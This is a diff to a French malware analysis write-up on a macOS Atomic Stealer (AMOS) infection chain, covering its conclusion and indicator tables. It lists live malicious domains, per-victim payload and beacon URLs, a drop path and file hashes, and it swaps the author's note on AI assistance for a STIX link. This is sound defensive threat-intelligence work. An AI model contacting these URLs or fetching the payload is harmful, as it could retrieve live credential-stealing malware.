@@ -422,9 +424,9 @@ Si le reste de la chaîne colle à ce point, alors ce que les 79 Ko contiennent 
 
 # Conclusion
 
-Quatre étages, et chacun se cache d'une manière différente : une URL enveloppée en base64 pour passer l'humain, un script shell bourré de leurres pour faire perdre du temps à l'analyste, des échappements octaux pour déjouer un grep, et enfin un Mach-O qui retire chaque chaîne, bâtit sa propre crypto et lie la clé de déchiffrement à l'intégrité de son propre code. Aucune de ces astuces n'est exotique prise isolément. Mises ensemble, elles suffisent à sortir d'une sandbox avec un verdict propre.
+Quatre stages, et chacun se cache d'une manière différente : une URL enveloppée en base64 pour passer l'humain, un script shell bourré de leurres pour faire perdre du temps à l'analyste, des échappements octaux pour déjouer un grep, et enfin un Mach-O qui retire chaque chaîne, bâtit sa propre crypto et lie la clé de déchiffrement à l'intégrité de son propre code. Aucune de ces astuces n'est exotique prise isolément. Mises ensemble, elles suffisent à sortir d'une sandbox avec un verdict propre.
 
-Le résumé honnête, c'est que la chaîne est cartographiée jusqu'à la dernière porte, et que cette porte porte maintenant un nom. Je sais comment la charge se protège, comment sa clé est construite, pourquoi les données restantes ne sortiront pas du fichier seul, et, avec une confiance raisonnable issue de la correspondance avec la littérature publique plutôt que du déchiffrement de cet échantillon précis, que la famille derrière est Atomic Stealer (AMOS). Ce que je n'ai toujours pas, c'est une preuve issue de ce build précis : le vrai AppleScript, la clé du second étage et la routine d'exfiltration elle-même sont tous restés hors de portée.
+Le résumé honnête, c'est que la chaîne est cartographiée jusqu'à la dernière porte, et que cette porte porte maintenant un nom. Je sais comment le payload se protège, comment sa clé est construite, pourquoi les données restantes ne sortiront pas du fichier seul, et, avec une confiance raisonnable issue de la correspondance avec la littérature publique plutôt que du déchiffrement de cet échantillon précis, que la famille derrière est Atomic Stealer (AMOS). Ce que je n'ai toujours pas, c'est une preuve issue de ce build précis : le vrai AppleScript, la clé du second stage et la routine d'exfiltration elle-même sont tous restés hors de portée.
 
 Donc si tu bosses sur le malware macOS et que quoi que ce soit là-dedans te paraît familier, si tu as un échantillon de la même famille ou un build apparenté, ou si tu repères simplement quelque chose que j'ai mal compris, j'aimerais sincèrement t'entendre. Les corrections sont aussi bienvenues que du nouveau matériel. Le reverse engineering n'est pas mon domaine, et ce write-up ne fera que gagner à être décortiqué.
 
@@ -432,7 +434,7 @@ Donc si tu bosses sur le malware macOS et que quoi que ce soit là-dedans te par
 
 # Indicateurs de compromission
 
-**Famille de malware :** Atomic macOS Stealer (AMOS), d'après la corrélation de TTP dans [Identifier la charge - Atomic Stealer (AMOS)](#identifier-la-charge---atomic-stealer-amos) ci-dessus. C'est une correspondance au niveau de la famille contre la littérature publique, pas une confirmation par déchiffrement de la charge de cet échantillon précis.
+**Famille de malware :** Atomic macOS Stealer (AMOS), d'après la corrélation de TTP dans [Identifier le payload - Atomic Stealer (AMOS)](#identifier-le-payload---atomic-stealer-amos) ci-dessus. C'est une correspondance au niveau de la famille contre la littérature publique, pas une confirmation par déchiffrement du payload de cet échantillon précis.
 
 ## Domaines
 
@@ -440,31 +442,31 @@ Les deux domaines ne sont pas signalés comme malveillants sur les bases CTI pub
 
 | Valeur           | Description                       |
 | ---------------- | --------------------------------- |
-| `haven-10.com`   | Hôte de distribution de la charge |
+| `haven-10.com`   | Hôte de distribution du payload |
 | `haven-vibe.com` | C2 de télémétrie / tracking victime |
 
 ## URL
 
 | Valeur                                                                                       | Description                                                                 |
 | -------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------- |
-| `https://haven-10.com/curl/fafbe689243ef2bc2563a9fab50b15212b077baca2427c3250b9b49c034e0aad` | Point d'entrée étage 0 ; sert l'étage 1. Jeton par victime, probablement à usage unique |
-| `https://haven-10.com/2kqYRM0DCrnyJgoS4gVLl_FHJRRdTUhGCbjyuYwpZ6c/kis/update`                | Charge Mach-O de l'étage 3                                                  |
-| `https://haven-vibe.com/api/metrics/run?event=pasted`                                        | Beacon d'infection ; se déclenche avant la récupération de la charge        |
+| `https://haven-10.com/curl/fafbe689243ef2bc2563a9fab50b15212b077baca2427c3250b9b49c034e0aad` | Point d'entrée stage 0 ; sert le stage 1. Token par victime, probablement à usage unique |
+| `https://haven-10.com/2kqYRM0DCrnyJgoS4gVLl_FHJRRdTUhGCbjyuYwpZ6c/kis/update`                | Payload Mach-O du stage 3                                                  |
+| `https://haven-vibe.com/api/metrics/run?event=pasted`                                        | Beacon d'infection ; se déclenche avant la récupération du payload        |
 
 ## Hashes
 
 | Algorithme | Valeur                                                             | Description                                  |
 | ---------- | ------------------------------------------------------------------ | -------------------------------------------- |
-| SHA-256    | `b58aca0fc7ac1c12dc5eb4c81d2d2439bb0d147df9899efc60fe9c4138ae15f4` | Loader zsh obfusqué de l'étage 1             |
-| SHA-256    | `281870414e00e8abefafaca2bb3be289e28e4943d10329892fbe55c90f935cb5` | Script zsh désobfusqué de l'étage 2          |
-| SHA-256    | `2546ca39aaf50e6f1e86072ac132928a315b5c3b4f0faffe21d8c93456aeef4e` | Binaire universel Mach-O de l'étage 3        |
-| SHA-1      | `0fa4ccf680210672ce370d82af503a74d68097ef`                         | Binaire universel Mach-O de l'étage 3        |
-| MD5        | `dde816624bd9b3da4d4cc0d7974e03af`                                 | Binaire universel Mach-O de l'étage 3        |
-| SSDEEP     | `3072:CUBIgpuIIP2nAiVwhzOq9exGDuFbSauEXw2nCiV4hzOqtexODuFb:/agYZPuAQwhzOq9ENQuCQ4hzOqtU` | Hash flou de l'étage 3, utile pour trouver des variantes reconstruites |
-| SHA-256    | `dc62ca701401c295833215828c557dae15e7d2610a3ee4c107aaeaa97e57d71e` | Étage 3, slice arm64 uniquement              |
-| SHA-256    | `d9deda9e16f1f0e78819da6c8e840fa057de884d6e6314da6a334132673e2794` | Étage 3, slice x86_64 uniquement             |
+| SHA-256    | `b58aca0fc7ac1c12dc5eb4c81d2d2439bb0d147df9899efc60fe9c4138ae15f4` | Loader zsh obfusqué du stage 1             |
+| SHA-256    | `281870414e00e8abefafaca2bb3be289e28e4943d10329892fbe55c90f935cb5` | Script zsh désobfusqué du stage 2          |
+| SHA-256    | `2546ca39aaf50e6f1e86072ac132928a315b5c3b4f0faffe21d8c93456aeef4e` | Binaire universel Mach-O du stage 3        |
+| SHA-1      | `0fa4ccf680210672ce370d82af503a74d68097ef`                         | Binaire universel Mach-O du stage 3        |
+| MD5        | `dde816624bd9b3da4d4cc0d7974e03af`                                 | Binaire universel Mach-O du stage 3        |
+| SSDEEP     | `3072:CUBIgpuIIP2nAiVwhzOq9exGDuFbSauEXw2nCiV4hzOqtexODuFb:/agYZPuAQwhzOq9ENQuCQ4hzOqtU` | Fuzzy hash du stage 3, utile pour trouver des variantes reconstruites |
+| SHA-256    | `dc62ca701401c295833215828c557dae15e7d2610a3ee4c107aaeaa97e57d71e` | Stage 3, slice arm64 uniquement              |
+| SHA-256    | `d9deda9e16f1f0e78819da6c8e840fa057de884d6e6314da6a334132673e2794` | Stage 3, slice x86_64 uniquement             |
 
-Le binaire de l'étage 3 est [disponible sur VirusTotal](https://www.virustotal.com/gui/file/2546ca39aaf50e6f1e86072ac132928a315b5c3b4f0faffe21d8c93456aeef4e).
+Le binaire du stage 3 est [disponible sur VirusTotal](https://www.virustotal.com/gui/file/2546ca39aaf50e6f1e86072ac132928a315b5c3b4f0faffe21d8c93456aeef4e).
 
 ## Autres artefacts
 
@@ -472,17 +474,17 @@ Le binaire de l'étage 3 est [disponible sur VirusTotal](https://www.virustotal.
 | ------------------ | ------------------------------------------------------------ | -------------------------------------------------------------- |
 | En-tête HTTP       | `user: AgIxVpYoHa0x75e70ntJinUYPQEz9sq8CjRlVdwqHL-MFy_PxI0p` | Identifiant par victime                                        |
 | En-tête HTTP       | `BuildID: AgIqxBZb-TnKd_Jro0epBynuU0_UawhKjCy0w41XWyII`      | Identifiant de build campagne / affilié                        |
-| Chemin de fichier  | `/tmp/helper`                                                | Emplacement de dépôt de l'étage 3, `chmod +x`, attributs étendus effacés |
+| Chemin de fichier  | `/tmp/helper`                                                | Emplacement de dépôt du stage 3, `chmod +x`, attributs étendus effacés |
 | Pattern d'URI      | `/curl/<64-hex>`, `/kis/update`                              | Branchement par préfixe de chemin sur l'hôte de distribution   |
-| Identifiant de signature | `setup-2345e5dcbb6d6682548b8830d6c9194095c6b87b`       | Identité de signature de code ad-hoc de l'étage 3              |
-| UUID Mach-O        | `f767520a-ae70-3058-a02b-81087307c896`                       | Étage 3, slice arm64                                           |
-| UUID Mach-O        | `e014fdb5-0db3-3052-8f68-2f6a1eb632bf`                       | Étage 3, slice x86_64                                          |
+| Identifiant de signature | `setup-2345e5dcbb6d6682548b8830d6c9194095c6b87b`       | Identité de signature de code ad-hoc du stage 3              |
+| UUID Mach-O        | `f767520a-ae70-3058-a02b-81087307c896`                       | Stage 3, slice arm64                                           |
+| UUID Mach-O        | `e014fdb5-0db3-3052-8f68-2f6a1eb632bf`                       | Stage 3, slice x86_64                                          |
 | Constante embarquée | `ccf64bd8006497c59ed49c7da3a581d1d7a8ad880d684dcdd59b5944e33be031` | `SHA-256(__TEXT.__text)` attendu stocké à `0x10000c070`, slice arm64. Épingle ce build précis, puisque toute recompilation le change |
 | Sel crypto         | `a967a8dc507282aaa53e8498c3b6606cb4308ff0efdb74cd7e1a42f99cb4e539` | Sel PBKDF2, stocké à `0x10000c0b0`, slice arm64               |
 
 ## Machines d'analyse blacklistées par l'échantillon
 
-Ce ne sont pas des indicateurs de compromission. Ce sont les identifiants matériels sur lesquels l'étage 3 refuse de tourner, codés en dur par l'opérateur après que ces machines ont servi à analyser un build antérieur. Si l'une d'elles est la tienne, considère-la comme grillée.
+Ce ne sont pas des indicateurs de compromission. Ce sont les identifiants matériels sur lesquels le stage 3 refuse de tourner, codés en dur par l'opérateur après que ces machines ont servi à analyser un build antérieur. Si l'une d'elles est la tienne, considère-la comme grillée.
 
 | Type            | Valeur                                 |
 | --------------- | -------------------------------------- |
@@ -494,4 +496,4 @@ Ce ne sont pas des indicateurs de compromission. Ce sont les identifiants matér
 
 ---
 
-*Le reverse engineering n'est pas ma spécialité, et une partie du travail sur le binaire de l'étage 3 a été faite avec l'aide de l'IA. Tout ce qui pouvait être vérifié de façon indépendante - les hashes, la comparaison de self-hash, la dérivation de clé - a été vérifié, et rien ici ne repose sur la seule assertion d'un modèle.*
+La liste complète des IOC est disponible au format STIX 2.1 : [`ioc/analyzing-amos-stealer-campaign.stix.json`](/files/ioc/analyzing-amos-stealer-campaign.stix.json.html) ([raw](/raw/ioc/analyzing-amos-stealer-campaign.stix.json)).
